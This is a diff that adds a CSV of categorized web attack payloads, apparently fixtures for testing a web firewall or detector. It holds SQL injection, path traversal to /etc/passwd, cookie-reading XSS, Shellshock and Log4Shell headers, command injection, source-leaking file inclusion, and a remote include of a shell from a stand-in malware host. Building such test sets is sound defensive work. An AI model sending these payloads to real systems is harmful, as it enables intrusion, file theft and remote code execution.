@@ -1,0 +1,24 @@
+group,name,location,payload
+SQL Injection,Boolean OR tautology,query,id=1' OR '1'='1
+SQL Injection,UNION SELECT,query,"id=-1 UNION SELECT 1,2,3--"
+SQL Injection,Time-based blind,query,id=1 AND SLEEP(5)--
+SQL Injection,Comment evasion,query,id=1/**/OR/**/1=1
+Path Traversal,etc/passwd,path,/../../../../etc/passwd
+Path Traversal,Encoded traversal,path,/..%2f..%2f..%2fetc%2fpasswd
+Path Traversal,Windows win.ini,path,/..\..\..\..\windows\win.ini
+XSS,Script tag,query,q=<script>alert(1)</script>
+XSS,Img onerror,query,q=<img src=x onerror=alert(1)>
+XSS,Javascript URI,query,q=javascript:alert(document.cookie)
+Shellshock,User-Agent CVE-2014-6271,header,User-Agent: () { :; }; echo; /bin/cat /etc/passwd
+Shellshock,Referer bash function,header,Referer: () { :; }; echo vulnerable
+Log4Shell,JNDI in header,header,X-Api-Version: ${jndi:ldap://127.0.0.1:1389/a}
+Log4Shell,JNDI in User-Agent,header,User-Agent: ${jndi:ldap://example.com/a}
+Command Injection,Semicolon cat,query,host=127.0.0.1;cat /etc/passwd
+Command Injection,Pipe id,query,ping=127.0.0.1|id
+Command Injection,Backtick,query,cmd=`id`
+File Inclusion,Local file include,query,file=/etc/passwd
+File Inclusion,PHP filter wrapper,query,file=php://filter/convert.base64-encode/resource=index.php
+File Inclusion,Remote file include,query,page=http://malware.example.com/shell.txt
+Scanner Recon,Nikto,header,User-Agent: Nikto/2.1.6
+Scanner Recon,sqlmap,header,User-Agent: sqlmap/1.5#stable (http://sqlmap.org)
+Scanner Recon,Nmap NSE,header,User-Agent: Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)
